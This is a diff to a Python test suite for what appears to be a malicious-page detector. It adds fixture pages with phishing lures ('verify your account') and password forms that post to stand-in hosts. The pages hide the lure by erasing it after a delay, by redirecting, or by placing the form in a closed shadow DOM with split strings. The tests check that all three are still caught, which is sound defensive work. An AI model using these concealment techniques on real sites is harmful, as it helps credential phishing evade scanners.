@@ -54,6 +54,15 @@ window.open("/popup");
     "/minuteur": b"""<!doctype html><title>Minuteur</title>
 <script>for (const t of [500, 2500, 5000]) setTimeout(() => fetch("/t" + t), t)</script>""",
     "/calme": b"<!doctype html><title>Calme</title><p>rien</p>",
+    "/efface": b"<!doctype html><title>Efface</title><p>verify your account</p>" + FORM % b"efface" + b"""<script>
+setTimeout(() => { document.body.innerHTML = "<p>Une page ordinaire, avec assez de mots.</p>"; }, 5000)</script>""",
+    "/etape": b"<!doctype html><title>Etape</title><p>verify your account</p>" + FORM % b"etape" + b"""<script>
+setTimeout(() => { location.href = "/arrivee"; }, 5000)</script>""",
+    "/arrivee": b"<!doctype html><title>Arrivee</title><p>Une page ordinaire, avec assez de mots.</p>",
+    # Coupé en deux : entier, le formulaire serait lu dans le script lui-même.
+    "/ombre": b"""<!doctype html><title>Ombre</title><p>Une page ordinaire, avec assez de mots.</p><div id="h"></div><script>
+document.getElementById("h").attachShadow({mode: "closed"}).innerHTML = "<p>verify your acc" + "ount</p><fo"
+  + "rm action='http://ferme.test/p'><input type='pass" + "word'></form>";</script>""",
 }
 
 class H(http.server.BaseHTTPRequestHandler):
@@ -82,7 +91,7 @@ class H(http.server.BaseHTTPRequestHandler):
 http.server.ThreadingHTTPServer(("0.0.0.0", 9000), H).serve_forever()
 '''
 
-_PATHS = ("/depart", "/tardive", "/refresh", "/minuteur", "/calme", "/dl/mise-a-jour.exe")
+_PATHS = ("/depart", "/tardive", "/refresh", "/minuteur", "/calme", "/dl/mise-a-jour.exe", "/efface", "/etape", "/ombre")
 
 
 @pytest.fixture(scope="module")
@@ -195,3 +204,14 @@ def test_quiet_page_stays_benign(captures):
     assert r["verdict"] == "benign" and r["triage"]["score"] == 5
     assert r["downloads"] == [] and r["dom"]["popups"] == [] and r["scripts"] == []
     assert len(r["screenshots"]) == 1
+
+
+@pytest.mark.parametrize("path,action,source", [
+    ("/efface", "http://efface.test/p", "initial"),
+    ("/etape", "http://etape.test/p", "/etape"),
+    ("/ombre", "http://ferme.test/p", "shadow-dom"),
+])
+def test_a_trap_shown_only_for_a_while_or_out_of_reach_counts(captures, path, action, source):
+    r = captures[path]
+    assert r["verdict"] == "malicious"
+    assert {f["action"]: f["source"].split(":9000")[-1] for f in r["dom"]["forms"]} == {action: source}
